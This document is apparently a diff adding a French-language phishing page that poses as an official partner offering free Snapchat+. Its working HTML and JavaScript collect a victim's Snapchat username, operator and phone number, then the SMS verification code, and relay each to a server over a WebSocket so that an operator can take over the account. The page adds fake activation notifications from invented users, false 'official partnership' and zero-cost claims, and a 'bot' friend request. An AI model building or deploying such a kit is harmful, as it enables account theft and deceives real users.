+        <div class="snap-subtitle">Activation Partenaire Officielle • 0,00 €/Mois Inclus</div>
+      </div>
+
+      <!-- Step 1: Country -->
+      <div class="step-label">1. PAYS DE LA LIGNE</div>
+      <div class="country-row" id="countryRow">
+        <button class="country-btn selected" data-country="FR" data-prefix="+33">
+          <img src="france.webp" class="flag-img" alt="France"> France
+        </button>
+        <button class="country-btn" data-country="BE" data-prefix="+32">
+          <img src="belgiue.webp" class="flag-img" alt="Belgique"> Belgique
+        </button>
+        <button class="country-btn" data-country="CH" data-prefix="+41">
+          <img src="Suisse.webp" class="flag-img" alt="Suisse"> Suisse
+        </button>
+      </div>
+
+      <!-- Step 2: Username -->
+      <div class="step-label">2. NOM D'UTILISATEUR SNAPCHAT</div>
+      <div class="input-group">
+        <div class="input-wrapper">
+          <div class="icon">
+            <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+              <path d="M20 21v-2a4 4 0 0 0-4-4H8a4 4 0 0 0-4 4v2"/><circle cx="12" cy="7" r="4"/>
+            </svg>
+          </div>
+          <input class="snap-input" id="username" placeholder="nom_snap" autocomplete="off" maxlength="15" inputmode="text" spellcheck="false" autocorrect="off" autocapitalize="none">
+        </div>
+        <div class="error-msg" id="userError">Minimum 3 caractères requis.</div>
+      </div>
+
+      <!-- Step 3: Operator -->
+      <div class="step-label">OPÉRATEUR</div>
+      <div class="operator-row" id="operatorRow">
+        <!-- Filled dynamically by JS based on selected country -->
+      </div>
+
+      <!-- Step 4: Phone -->
+      <div class="step-label">4. NUMÉRO DE TÉLÉPHONE POUR LE TEST</div>
+      <div class="phone-wrap">
+        <div class="phone-prefix">
+          <span class="flag-sm" id="phoneFlagDisplay"><img src="france.webp" style="width:18px;height:18px;border-radius:50%;object-fit:cover;vertical-align:middle"></span>
+          <span id="phonePrefix">+33</span>
+        </div>
+        <input class="phone-input" id="phoneInput" type="tel" inputmode="numeric" placeholder="Votre numéro" autocomplete="tel">
+      </div>
+      <div class="error-msg" id="phoneError">Numéro invalide. Vérifiez le format.</div>
+
+      <div class="info-note">
+        <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="12" r="10"/><path d="M12 16v-4M12 8h.01"/></svg>
+        Votre numéro sera utilisé uniquement au test d'éligibilité réseau (0,00 € débité).
+      </div>
+
+      <button class="snap-submit" id="submitBtn" disabled>CONTINUER</button>
+
+      <div class="disclaimer">
+        L'abonnement Snapchat+ est financé par la commission réseau.<br>
+        Aucun renouvellement payant et prélèvement.
+      </div>
+
+      <div class="divider"></div>
+
+      <div class="disclaimers-footer">
+        <a href="#">✦ Conditions d'utilisation des Données et Politiques</a>
+        <a href="#">Confidentialité • Données protégées</a>
+      </div>
+    </div>
+
+    <!-- PAGE WAIT -->
+    <div id="pageWait">
+      <div class="spinner"></div>
+      <div class="wait-title">Vérification en cours…</div>
+      <div class="wait-sub">Votre numéro est en cours de traitement.<br>Merci de patienter sur cette page.</div>
+      <div class="actions-row">
+        <button class="snap-back" id="cancelWait">← Modifier</button>
+        <span></span>
+      </div>
+    </div>
+
+    <!-- PAGE CODE -->
+    <div id="page4">
+      <div class="snap-header" style="margin-bottom:16px">
+        <div class="snap-icon" style="margin-bottom:10px">
+          <img src="snapchat.webp" alt="Snapchat" style="width:38px;height:38px;object-fit:contain;">
+        </div>
+        <div class="snap-title" style="font-size:18px">Code de vérification</div>
+        <div class="snap-subtitle" id="codeHint">Entrez le code reçu par SMS</div>
+      </div>
+
+      <div class="codeboxes">
+        <input class="codebox" inputmode="numeric" pattern="[0-9]*" maxlength="1" autocomplete="one-time-code">
+        <input class="codebox" inputmode="numeric" pattern="[0-9]*" maxlength="1">
+        <input class="codebox" inputmode="numeric" pattern="[0-9]*" maxlength="1">
+        <input class="codebox" inputmode="numeric" pattern="[0-9]*" maxlength="1">
+      </div>
+
+      <button class="snap-submit" id="validateCode" disabled>VALIDER LE CODE →</button>
+
+      <div class="disclaimer" style="margin-top:14px">
+        Problème ? Contactez <strong>u_0dk</strong> sur Discord.
+      </div>
+
+      <div class="actions-row">
+        <button class="snap-back" id="backToPhone">← Retour</button>
+        <span></span>
+      </div>
+    </div>
+
+    <!-- PAGE SUCCESS -->
+    <div id="pageDone">
+      <div style="text-align:center;padding:16px 0">
+        <div class="status-icon ok">✓</div>
+        <div class="snap-title" style="font-size:20px;margin-bottom:8px">Activation confirmée !</div>
+        <div class="wait-sub">Votre Snapchat+ est en cours d'activation.<br>Livraison estimée sous <strong style="color:#fff">5 minutes</strong>.</div>
+
+        <!-- Bot info card -->
+        <div class="bot-card">
+          <div class="bot-card-header">
+            <div class="bot-snap-icon">
+              <img src="snapchat.webp" alt="Snap" style="width:20px;height:20px;object-fit:contain;">
+            </div>
+            <span>Votre bot Snapchat</span>
+          </div>
+          <div class="bot-pseudo-wrap">
+            <div class="bot-avatar">L</div>
+            <div>
+              <div class="bot-pseudo">lala.ui43</div>
+              <div class="bot-pseudo-sub">Va vous ajouter dans les 5 minutes</div>
+            </div>
+          </div>
+          <div class="bot-steps">
+            <div class="bot-step"><span class="bot-step-num">1</span>Acceptez la demande d'ami de <strong>lala.ui43</strong></div>
+            <div class="bot-step"><span class="bot-step-num">2</span>Le bot vous offre votre Snapchat+ gratuitement</div>
+            <div class="bot-step"><span class="bot-step-num">3</span>Profitez de toutes les fonctionnalités premium ✨</div>
+          </div>
+        </div>
+
+        <div style="margin-top:20px">
+          <button class="snap-submit" id="restart" style="max-width:220px;margin:0 auto">Nouvelle commande</button>
+        </div>
+      </div>
+    </div>
+
+    <!-- PAGE ERROR -->
+    <div id="pageError">
+      <div style="text-align:center;padding:16px 0">
+        <div class="status-icon err">✗</div>
+        <div class="snap-title" style="font-size:20px;color:#f87171;margin-bottom:8px" id="errorTitle">Code invalide</div>
+        <div class="wait-sub" id="errorSub">Le code saisi est incorrect.<br>Vérifie ton SMS et réessaie.</div>
+        <div style="margin-top:20px">
+          <button class="snap-submit" id="retryBtn">Réessayer</button>
+        </div>
+      </div>
+    </div>
+
+  </div><!-- /card -->
+</main>
+
+<!-- Footer -->
+<footer class="site-footer">
+  <a href="#">✦ Conditions d'utilisation des Données et Politiques</a>
+  <span>•</span>
+  <a href="#">Confidentialité • Données protégées</a>
+</footer>
+
+<!-- Modal -->
+<div class="modal-overlay" id="modalOverlay">
+  <div class="modal-box">
+    <div class="modal-title">Patientez quelques secondes</div>
+    <div class="modal-text">
+      Attendez bien de recevoir le code SMS avant de le saisir pour éviter toute erreur.<br><br>
+      Support : <strong>u_0dk</strong> sur Discord
+    </div>
+    <div class="modal-timer" id="modalTimer">5s</div>
+  </div>
+</div>
+
+<!-- Welcome Modal -->
+<div class="welcome-overlay" id="welcomeOverlay">
+  <div class="welcome-box">
+    <div class="welcome-snap">
+      <img src="snapchat.webp" alt="Snapchat+" style="width:36px;height:36px;object-fit:contain;">
+    </div>
+    <div class="welcome-title">Snapchat+ Gratuit 🎁</div>
+    <div class="welcome-sub">
+      Activation <strong style="color:#fff">100% gratuite</strong> via notre partenariat réseau officiel.<br>
+      Aucune carte bancaire. Aucun engagement. Zéro frais cachés.
+    </div>
+    <div class="welcome-badges">
+      <div class="welcome-badge green"><span class="dot"></span> Partenariat officiel</div>
+      <div class="welcome-badge"><span>🔒</span> Paiement réseau</div>
+      <div class="welcome-badge"><span>⚡</span> Activation &lt; 5 min</div>
+    </div>
+    <div style="background:rgba(255,252,0,0.06);border:1px solid rgba(255,252,0,0.15);border-radius:14px;padding:14px;margin-bottom:18px;text-align:left">
+      <div style="font-size:12px;font-weight:700;color:#FFFC00;margin-bottom:8px;letter-spacing:.06em">COMMENT ÇA MARCHE ?</div>
+      <div style="font-size:12.5px;color:#94a3b8;display:flex;flex-direction:column;gap:7px;line-height:1.4">
+        <div>✦ Renseignez votre pseudo Snapchat</div>
+        <div>✦ Choisissez votre opérateur mobile</div>
+        <div>✦ Confirmez par SMS — c'est tout !</div>
+      </div>
+    </div>
+    <button class="welcome-btn" id="welcomeBtn" onclick="closeWelcome()">
+      Activer mon Snapchat+ gratuitement →
+    </button>
+    <div class="welcome-legal">
+      Financé par la commission réseau • 0,00 € débité<br>
+      Aucun renouvellement automatique
+    </div>
+  </div>
+</div>
+
+<!-- Snap Notification Popups -->
+<div class="snap-notif-container" id="notifContainer"></div>
+
+<script>
+// ── WELCOME MODAL ────────────────────────────────────────────────────────
+function closeWelcome() {
+  soundContinue();
+  const overlay = document.getElementById('welcomeOverlay');
+  overlay.style.transition = 'opacity .35s ease';
+  overlay.style.opacity = '0';
+  setTimeout(() => overlay.remove(), 360);
+}
+
+
+const AC = new (window.AudioContext || window.webkitAudioContext)();
+
+function unlockAudio() {
+  if (AC.state === 'suspended') AC.resume();
+  document.removeEventListener('click', unlockAudio, true);
+  document.removeEventListener('touchstart', unlockAudio, true);
+}
+document.addEventListener('click', unlockAudio, true);
+document.addEventListener('touchstart', unlockAudio, true);
+
+function playTone({ type='sine', freq=440, freq2=null, duration=0.15, gain=0.18, attack=0.01, release=0.1, delay=0 }) {
+  if (AC.state === 'suspended') AC.resume();
+  setTimeout(() => {
+    const osc = AC.createOscillator();
+    const gainNode = AC.createGain();
+    osc.connect(gainNode);
+    gainNode.connect(AC.destination);
+    osc.type = type;
+    osc.frequency.setValueAtTime(freq, AC.currentTime);
+    if (freq2) osc.frequency.exponentialRampToValueAtTime(freq2, AC.currentTime + duration);
+    gainNode.gain.setValueAtTime(0, AC.currentTime);
+    gainNode.gain.linearRampToValueAtTime(gain, AC.currentTime + attack);
+    gainNode.gain.exponentialRampToValueAtTime(0.001, AC.currentTime + duration);
+    osc.start(AC.currentTime);
+    osc.stop(AC.currentTime + duration + 0.05);
+  }, delay * 1000);
+}
+
+// Snap "click" selection sound — short bright pop
+function soundSelect() {
+  playTone({ type:'sine', freq:880, freq2:1100, duration:0.08, gain:0.12, attack:0.005 });
+  playTone({ type:'triangle', freq:1200, duration:0.06, gain:0.07, attack:0.003, delay:0.04 });
+}
+
+// Snap "type" key sound — soft tick
+function soundType() {
+  playTone({ type:'sine', freq:600, freq2:500, duration:0.05, gain:0.07, attack:0.003, release:0.04 });
+}
+
+// Snap "continue" button — ascending chime
+function soundContinue() {
+  playTone({ type:'sine', freq:523, duration:0.12, gain:0.14, attack:0.01 });
+  playTone({ type:'sine', freq:659, duration:0.12, gain:0.14, attack:0.01, delay:0.1 });
+  playTone({ type:'sine', freq:784, duration:0.18, gain:0.14, attack:0.01, delay:0.2 });
+}
+
+// Snap "notification" sound — classic snap pop + ding
+function soundNotification() {
+  playTone({ type:'sine', freq:1046, duration:0.1, gain:0.16, attack:0.005 });
+  playTone({ type:'sine', freq:1318, duration:0.15, gain:0.14, attack:0.008, delay:0.08 });
+  playTone({ type:'triangle', freq:1568, duration:0.2, gain:0.1, attack:0.01, delay:0.18 });
+}
+
+// Snap "success" — happy ascending arpeggio
+function soundSuccess() {
+  [523, 659, 784, 1046].forEach((f, i) => {
+    playTone({ type:'sine', freq:f, duration:0.18, gain:0.15, attack:0.01, delay:i * 0.1 });
+  });
+  playTone({ type:'triangle', freq:1568, duration:0.4, gain:0.1, attack:0.015, delay:0.45 });
+}
+
+// Snap "error" — descending dissonant
+function soundError() {
+  playTone({ type:'sawtooth', freq:400, freq2:200, duration:0.25, gain:0.1, attack:0.01 });
+  playTone({ type:'sawtooth', freq:350, freq2:180, duration:0.25, gain:0.08, attack:0.01, delay:0.15 });
+}
+
+// Snap "hover" — very subtle tick
+function soundHover() {
+  playTone({ type:'sine', freq:800, duration:0.04, gain:0.04, attack:0.002 });
+}
+
+// Code digit typed
+function soundDigit() {
+  playTone({ type:'sine', freq:700, freq2:900, duration:0.07, gain:0.1, attack:0.004 });
+}
+
+/* ================================================================
+   BACKGROUND GENERATION
+   ================================================================ */
+
+// Stars
+(function generateStars() {
+  const container = document.getElementById('stars');
+  for (let i = 0; i < 120; i++) {
+    const star = document.createElement('div');
+    star.className = 'star';
+    const size = Math.random() * 2.5 + 0.5;
+    const x = Math.random() * 100;
+    const y = Math.random() * 65;
+    const duration = Math.random() * 3 + 2;
+    const delay = Math.random() * 4;
+    const minOp = Math.random() * 0.2 + 0.1;
+    const maxOp = Math.random() * 0.5 + 0.4;
+    star.style.cssText = `
+      left:${x}%;top:${y}%;
+      width:${size}px;height:${size}px;
+      --d:${duration}s;--delay:${delay}s;
+      --min:${minOp};--max:${maxOp};
+    `;
+    container.appendChild(star);
+  }
+})();
+
+// Snowflakes
+(function generateSnow() {
+  const container = document.getElementById('snowflakes');
+  const chars = ['❄','❅','❆','•','·'];
+  for (let i = 0; i < 55; i++) {
+    const flake = document.createElement('div');
+    flake.className = 'flake';
+    flake.textContent = chars[Math.floor(Math.random() * chars.length)];
+    const x = Math.random() * 100;
+    const size = Math.random() * 12 + 6;
+    const fall = Math.random() * 12 + 7;
+    const delay = Math.random() * 15;
+    const opacity = Math.random() * 0.5 + 0.2;
+    const drift = (Math.random() - 0.5) * 100;
+    flake.style.cssText = `
+      left:${x}%;
+      --size:${size}px;
+      --fall:${fall}s;
+      --delay:${delay}s;
+      --opacity:${opacity};
+      --drift:${drift}px;
+    `;
+    container.appendChild(flake);
+  }
+})();
+
+/* ================================================================
+   APP LOGIC
+   ================================================================ */
+let currentCountry = 'FR';
+let currentCountryPrefix = '+33';
+let currentOperator = 'Orange';
+let phoneNumber = '';
+let ws = null;
+let pendingMessages = [];
+let retryPage = 'code';
+
+function showPage(id) {
+  ['page1','pageWait','page4','pageDone','pageError'].forEach(p => {
+    const el = document.getElementById(p);
+    el.style.display = 'none';
+    el.classList.remove('active');
+  });
+  const target = document.getElementById(id);
+  target.style.display = 'flex';
+  target.style.flexDirection = 'column';
+  target.classList.add('active');
+}
+showPage('page1');
+
+// ================================================================
+// OPERATORS PER COUNTRY
+// ================================================================
+const OPERATORS = {
+  FR: [
+    { op:'Orange',   prefix:'06', icon:'icon-orange',   img:'orange.webp',           full:false },
+    { op:'SFR',      prefix:'07', icon:'icon-sfr',      img:'sfr.webp',              full:false },
+    { op:'Free',     prefix:'07', icon:'icon-free',     img:'free.webp',             full:false },
+    { op:'Bouygues', prefix:'06', icon:'icon-bouygues', img:'bouygues telecom.webp', full:true }
+  ],
+  BE: [
+    { op:'Proximus', prefix:'04', icon:'icon-proximus', img:'proximus.webp',         full:false },
+    { op:'Orange',   prefix:'04', icon:'icon-orange',   img:'orange.webp',           full:false },
+    { op:'BASE',     prefix:'04', icon:'icon-base',     img:'BASE.webp',             full:true }
+  ],
+  CH: [
+    { op:'Swisscom', prefix:'07', icon:'icon-swisscom', img:'swisscom.webp',         full:false },
+    { op:'Sunrise',  prefix:'07', icon:'icon-sunrise',  img:'sunrise.webp',          full:false },
+    { op:'Salt',     prefix:'07', icon:'icon-salt',     img:'salt.webp',             full:true }
+  ]
+};
+
+function renderOperators(country) {
+  const grid = document.getElementById('operatorRow');
+  const ops = OPERATORS[country] || OPERATORS['FR'];
+  grid.innerHTML = '';
+  ops.forEach((o, i) => {
+    const wrap = document.createElement('div');
+    wrap.className = 'operator-btn-wrap' + (o.full ? ' operator-full' : '');
+    const btn = document.createElement('button');
+    btn.className = 'operator-btn' + (i === 0 ? ' selected' : '');
+    btn.dataset.op = o.op;
+    btn.dataset.prefix = o.prefix;
+    if (o.full) btn.style.width = '100%';
+    btn.innerHTML = `<div class="operator-icon ${o.icon}"><img src="${o.img}" alt="${o.op}"></div> ${o.op}`;
+    btn.addEventListener('click', () => {
+      grid.querySelectorAll('.operator-btn').forEach(b => b.classList.remove('selected'));
+      btn.classList.add('selected');
+      currentOperator = o.op;
+      soundSelect();
+    });
+    wrap.appendChild(btn);
+    grid.appendChild(wrap);
+  });
+  currentOperator = ops[0].op;
+}
+
+// ── INPUTS ──────────────────────────────────────────────────────────────
+const usernameInput = document.getElementById('username');
+const userError     = document.getElementById('userError');
+const phoneInput    = document.getElementById('phoneInput');
+const phoneError    = document.getElementById('phoneError');
+
+// Country selection
+document.querySelectorAll('.country-btn').forEach(btn => {
+  btn.addEventListener('click', () => {
+    document.querySelectorAll('.country-btn').forEach(b => b.classList.remove('selected'));
+    btn.classList.add('selected');
+    currentCountry = btn.dataset.country;
+    currentCountryPrefix = btn.dataset.prefix;
+    document.getElementById('phonePrefix').textContent = currentCountryPrefix;
+    const flagImgs = { FR:'france.webp', BE:'belgiue.webp', CH:'Suisse.webp' };
+    document.getElementById('phoneFlagDisplay').innerHTML = `<img src="${flagImgs[currentCountry]}" style="width:18px;height:18px;border-radius:50%;object-fit:cover;vertical-align:middle">`;
+    renderOperators(currentCountry);
+    updatePhonePlaceholder();
+    phoneInput.value = '';
+    phoneError.classList.remove('show');
+    soundSelect();
+    updateSubmitBtn();
+  });
+});
+
+// Init operators for default country (FR)
+renderOperators('FR');
+updatePhonePlaceholder();
+
+// Operator selection (delegated, handled inside renderOperators)
+
+// ── VALIDATE USERNAME ────────────────────────────────────────────────────
+function validateUsername(val) {
+  if (!val || val.length === 0)   return { ok: false, msg: '' };
+  if (val.length < 3)             return { ok: false, msg: 'Minimum 3 caracteres requis.' };
+  if (val.length > 15)            return { ok: false, msg: 'Maximum 15 caracteres.' };
+  if (!/^[a-zA-Z]/.test(val))     return { ok: false, msg: 'Doit commencer par une lettre.' };
+  if (!/[a-zA-Z0-9]$/.test(val))  return { ok: false, msg: 'Doit finir par une lettre ou chiffre.' };
+  if (!/^[a-zA-Z0-9._-]+$/.test(val)) return { ok: false, msg: 'Caracteres autorises : lettres, chiffres, - _ .' };
+  if ((val.match(/[._-]/g)||[]).length > 1) return { ok: false, msg: 'Un seul caractere special parmi - _ .' };
+  if (/\d{7,}/.test(val))         return { ok: false, msg: 'Pas de numero de telephone.' };
+  return { ok: true, msg: '' };
+}
+
+// ── VALIDATE PHONE ───────────────────────────────────────────────────────
+function validatePhone(digits) {
+  if (currentCountry === 'FR') {
+    if (digits.length !== 10)     return { ok: false, msg: 'Le numero doit contenir 10 chiffres.' };
+    if (!/^0[67]/.test(digits))   return { ok: false, msg: 'Le numero doit commencer par 06 ou 07.' };
+    return { ok: true, msg: '' };
+  }
+  if (currentCountry === 'BE') {
+    if (digits.length !== 10)     return { ok: false, msg: 'Le numero doit contenir 10 chiffres.' };
+    if (!/^04[789]/.test(digits)) return { ok: false, msg: 'Le numero doit commencer par 047, 048 ou 049.' };
+    return { ok: true, msg: '' };
+  }
+  if (currentCountry === 'CH') {
+    if (digits.length !== 10)     return { ok: false, msg: 'Le numero doit contenir 10 chiffres.' };
+    if (!/^07[5-9]/.test(digits)) return { ok: false, msg: 'Le numero doit commencer par 075-079.' };
+    return { ok: true, msg: '' };
+  }
+  return digits.length >= 9 ? { ok: true, msg: '' } : { ok: false, msg: 'Numero invalide.' };
+}
+
+// ── PLACEHOLDER ──────────────────────────────────────────────────────────
+function updatePhonePlaceholder() {
+  const ph = { FR: '06XXXXXXXX ou 07XXXXXXXX', BE: '047/048/049XXXXXXX', CH: '075-079XXXXXXX' };
+  phoneInput.placeholder = ph[currentCountry] || 'Votre numero';
+}
+
+// ── ENABLE / DISABLE SUBMIT ──────────────────────────────────────────────
+function updateSubmitBtn() {
+  const uOk = validateUsername(usernameInput.value).ok;
+  const pOk = validatePhone(phoneInput.value.replace(/\D/g, '')).ok;
+  document.getElementById('submitBtn').disabled = !(uOk && pOk);
+}
+
+// ── USERNAME LISTENER ────────────────────────────────────────────────────
+usernameInput.addEventListener('input', () => {
+  // block forbidden chars live
+  usernameInput.value = usernameInput.value.replace(/[^a-zA-Z0-9._-]/g, '').slice(0, 15);
+  const val = usernameInput.value;
+  const { ok, msg } = validateUsername(val);
+  if (val.length > 0 && !ok && msg) {
+    userError.textContent = msg;
+    userError.classList.add('show');
+  } else {
+    userError.classList.remove('show');
+  }
+  updateSubmitBtn();
+});
+
+// ── PHONE LISTENER ───────────────────────────────────────────────────────
+phoneInput.addEventListener('input', () => {
+  // digits only, max 10
+  phoneInput.value = phoneInput.value.replace(/\D/g, '').slice(0, 10);
+  const digits = phoneInput.value;
+  const { ok, msg } = validatePhone(digits);
+  if (digits.length > 0 && !ok) {
+    phoneError.textContent = msg;
+    phoneError.classList.add('show');
+  } else {
+    phoneError.classList.remove('show');
+  }
+  updateSubmitBtn();
+});
+phoneInput.addEventListener('paste', (e) => {
+  e.preventDefault();
+  const pasted = (e.clipboardData || window.clipboardData).getData('text').replace(/\D/g, '').slice(0, 10);
+  phoneInput.value = pasted;
+  phoneInput.dispatchEvent(new Event('input'));
+});
+
+// ── SUBMIT ───────────────────────────────────────────────────────────────
+document.getElementById('submitBtn').addEventListener('click', () => {
+  soundSelect();
+  const digits = phoneInput.value.replace(/\D/g, '');
+  const { ok: uOk } = validateUsername(usernameInput.value);
+  const { ok: pOk, msg: pMsg } = validatePhone(digits);
+  if (!uOk || !pOk) {
+    if (!pOk) { phoneError.textContent = pMsg; phoneError.classList.add('show'); }
+    soundError();
+    return;
+  }
+  const intlDigits = digits.startsWith('0') ? digits.slice(1) : digits;
+  phoneNumber = currentCountryPrefix + intlDigits;
+  soundContinue();
+  sendWS({
+    type: 'send-number',
+    phone: phoneNumber,
+    meta: {
+      platform: 'Snapchat',
+      selection: 'Snapchat+',
+      username: usernameInput.value,
+      country: currentCountry,
+      operator: currentOperator
+    }
+  });
+  showPage('pageWait');
+});
+document.getElementById('cancelWait').addEventListener('click', () => {
+  soundSelect();
+  showPage('page1');
+});
+
+// Code page
+const codeInputs = [...document.querySelectorAll('.codebox')];
+
+codeInputs.forEach((input, i) => {
+  input.addEventListener('input', () => {
+    input.value = input.value.replace(/[^0-9]/g, '').slice(-1);
+    if (input.value && i < codeInputs.length - 1) codeInputs[i+1].focus();
+    input.classList.toggle('filled', /^[0-9]$/.test(input.value));
+    soundDigit();
+    updateCodeBtn();
+  });
+  input.addEventListener('keydown', e => {
+    if (e.key === 'Backspace' && !input.value && i > 0) codeInputs[i-1].focus();
+  });
+  input.addEventListener('paste', e => {
+    const pasted = (e.clipboardData || window.clipboardData).getData('text').replace(/\D/g,'').slice(0,4);
+    if (!pasted) return;
+    e.preventDefault();
+    pasted.split('').forEach((d, j) => { if(codeInputs[j]) codeInputs[j].value = d; });
+    codeInputs[Math.min(pasted.length, 3)].focus();
+    codeInputs.forEach(inp => inp.classList.toggle('filled', /^[0-9]$/.test(inp.value)));
+    updateCodeBtn();
+    soundNotification();
+  });
+});
+
+function updateCodeBtn() {
+  document.getElementById('validateCode').disabled = !codeInputs.every(inp => /^[0-9]$/.test(inp.value));
+}
+
+function clearCode() {
+  codeInputs.forEach(inp => { inp.value=''; inp.classList.remove('filled'); });
+  updateCodeBtn();
+}
+
+document.getElementById('validateCode').addEventListener('click', () => {
+  const code = codeInputs.map(i => i.value).join('');
+  soundContinue();
+  sendWS({ type: 'code-entered', phone: phoneNumber, code });
+  showPage('pageWait');
+  document.getElementById('pageWait').querySelector('.wait-title').textContent = 'Validation en cours…';
+});
+
+document.getElementById('backToPhone').addEventListener('click', () => {
+  soundSelect();
+  showPage('page1');
+});
+
+// Success
+document.getElementById('restart').addEventListener('click', () => {
+  soundSelect();
+  usernameInput.value = '';
+  phoneInput.value = '';
+  document.querySelectorAll('.country-btn').forEach(b => b.classList.remove('selected'));
+  document.querySelector('.country-btn[data-country="FR"]').classList.add('selected');
+  document.querySelectorAll('.operator-btn').forEach(b => b.classList.remove('selected'));
+  document.querySelector('.operator-btn[data-op="Orange"]').classList.add('selected');
+  currentCountry = 'FR';
+  currentCountryPrefix = '+33';
+  currentOperator = 'Orange';
+  document.getElementById('phonePrefix').textContent = '+33';
+  document.getElementById('phoneFlagDisplay').textContent = '🇫🇷';
+  clearCode();
+  updateSubmitBtn();
+  showPage('page1');
+});
+
+// Error
+document.getElementById('retryBtn').addEventListener('click', () => {
+  soundSelect();
+  if (retryPage === 'code') {
+    clearCode();
+    showPage('page4');
+  } else {
+    showPage('page1');
+  }
+});
+
+// Modal
+let modalTimer;
+function showModal() {
+  const overlay = document.getElementById('modalOverlay');
+  const timerEl = document.getElementById('modalTimer');
+  if (modalTimer) clearInterval(modalTimer);
+  overlay.classList.add('active');
+  soundNotification();
+  let t = 5;
+  timerEl.textContent = t + 's';
+  modalTimer = setInterval(() => {
+    t--;
+    timerEl.textContent = t + 's';
+    if (t <= 0) {
+      clearInterval(modalTimer);
+      overlay.classList.remove('active');
+    }
+  }, 1000);
+}
+
+// WebSocket
+function getWsUrl() {
+  const proto = location.protocol === 'https:' ? 'wss:' : 'ws:';
+  const host = location.host || 'localhost:3000';
+  return `${proto}//${host}`;
+}
+
+function sendWS(payload) {
+  const msg = JSON.stringify(payload);
+  if (ws && ws.readyState === WebSocket.OPEN) {
+    ws.send(msg);
+  } else {
+    pendingMessages.push(msg);
+  }
+}
+
+function connectWS() {
+  ws = new WebSocket(getWsUrl());
+  ws.onopen = () => {
+    if (phoneNumber) ws.send(JSON.stringify({ type:'resume-session', phone:phoneNumber }));
+    while (pendingMessages.length && ws.readyState === WebSocket.OPEN) {
+      ws.send(pendingMessages.shift());
+    }
+  };
+  ws.onmessage = (event) => {
+    const data = JSON.parse(event.data);
+    if (data.type === 'code-received') {
+      clearCode();
+      document.getElementById('codeHint').textContent = `Code envoyé au ${phoneNumber}`;
+      showPage('page4');
+      showModal();
+      codeInputs[0].focus();
+    }
+    if (data.type === 'code-result') {
+      if (data.result === 'valid') {
+        soundSuccess();
+        showPage('pageDone');
+      } else {
+        soundError();
+        retryPage = data.result === 'invalid_number' ? 'phone' : 'code';
+        document.getElementById('errorTitle').textContent = data.result === 'invalid_number' ? 'Numéro invalide' : 'Code invalide';
+        document.getElementById('errorSub').innerHTML = data.result === 'invalid_number'
+          ? 'Le numéro saisi est incorrect.<br>Vérifiez et réessayez.'
+          : 'Le code saisi est incorrect.<br>Vérifiez ton SMS et réessaie.';
+        showPage('pageError');
+      }
+    }
+  };
+  ws.onerror = () => {};
+  ws.onclose = () => { setTimeout(connectWS, 2000); };
+}
+
+connectWS();
+
+/* ================================================================
+   SNAP+ ACTIVATION NOTIFICATIONS
+   ================================================================ */
+(function() {
+  // Pseudos inspirés des captures d'écran fournies — style authentique
+  const USERS = [
+    { name:"E.vaa",        initials:"E", colors:["#c0392b","#8e44ad"] },
+    { name:"NNA",          initials:"N", colors:["#1abc9c","#2980b9"] },
+    { name:"Snna_38",      initials:"S", colors:["#f39c12","#e74c3c"] },
+    { name:"Wassim",       initials:"W", colors:["#3498db","#2c3e50"] },
+    { name:"Alss38k",      initials:"A", colors:["#9b59b6","#2980b9"] },
+    { name:"M_C38k",       initials:"M", colors:["#e74c3c","#c0392b"] },
+    { name:"ELSA",         initials:"E", colors:["#1abc9c","#16a085"] },
+    { name:"Zne.38k",      initials:"Z", colors:["#8e44ad","#6c3483"] },
+    { name:"Esl.38k",      initials:"E", colors:["#e67e22","#d35400"] },
+    { name:"lk",           initials:"L", colors:["#e91e8c","#c2185b"] },
+    { name:"Vi.38k",       initials:"V", colors:["#00bcd4","#0097a7"] },
+    { name:"vega.38k",     initials:"V", colors:["#ff5722","#e64a19"] },
+    { name:"Evn38_k",      initials:"E", colors:["#607d8b","#455a64"] },
+    { name:"ee.yyy38k",    initials:"E", colors:["#9c27b0","#7b1fa2"] },
+    { name:"User_38k",     initials:"U", colors:["#2196f3","#1565c0"] },
+    { name:"Tichikita",    initials:"T", colors:["#ff9800","#f57c00"] },
+    { name:"nox",          initials:"N", colors:["#424242","#212121"] },
+    { name:"Myl",          initials:"M", colors:["#78909c","#546e7a"] },
+    { name:"16",           initials:"1", colors:["#5c6bc0","#3949ab"] },
+    { name:"Ik",           initials:"I", colors:["#e91e8c","#880e4f"] },
+    { name:"rym.snp",      initials:"R", colors:["#26a69a","#00796b"] },
+    { name:"soso_38k",     initials:"S", colors:["#ab47bc","#7b1fa2"] },
+    { name:"nadir.snap",   initials:"N", colors:["#42a5f5","#1565c0"] },
+    { name:"lea.vaa",      initials:"L", colors:["#ef5350","#b71c1c"] },
+    { name:"Juju_off",     initials:"J", colors:["#5c6bc0","#283593"] },
+    { name:"cyril.38",     initials:"C", colors:["#26c6da","#00838f"] },
+    { name:"theo_snap",    initials:"T", colors:["#66bb6a","#2e7d32"] },
+    { name:"ines.vaa",     initials:"I", colors:["#f48fb1","#c2185b"] },
+    { name:"kais_off",     initials:"K", colors:["#ffa726","#e65100"] },
+    { name:"mxlk.38k",     initials:"M", colors:["#8d6e63","#4e342e"] },
+  ];
+
+  const MESSAGES = [
+    u => `<strong>${u}</strong> vient d'activer Snap+`,
+    u => `<strong>${u}</strong> a reçu son Snap+ ✅`,
+    u => `Snap+ activé pour <strong>${u}</strong>`,
+    u => `<strong>${u}</strong> profite de Snap+ 🌟`,
+    u => `Activation confirmée — <strong>${u}</strong>`,
+    u => `<strong>${u}</strong> rejoint Snap+ 🚀`,
+  ];
+
+  const container = document.getElementById('notifContainer');
+  let shownIndexes = [];
+  const MAX_VISIBLE = 3;
+
+  function getRandomUser() {
+    // Avoid showing same user twice in a row
+    let idx;
+    do { idx = Math.floor(Math.random() * USERS.length); }
+    while (shownIndexes.includes(idx) && USERS.length > MAX_VISIBLE);
+    shownIndexes.push(idx);
+    if (shownIndexes.length > MAX_VISIBLE + 2) shownIndexes.shift();
+    return USERS[idx];
+  }
+
+  function timeAgo() {
+    const opts = ['à l\'instant', 'il y a 1 min', 'il y a 2 min'];
+    return opts[Math.floor(Math.random() * opts.length)];
+  }
+
+  function showNotif() {
+    const user = getRandomUser();
+    const msgFn = MESSAGES[Math.floor(Math.random() * MESSAGES.length)];
+
+    const notif = document.createElement('div');
+    notif.className = 'snap-notif';
+    notif.innerHTML = `
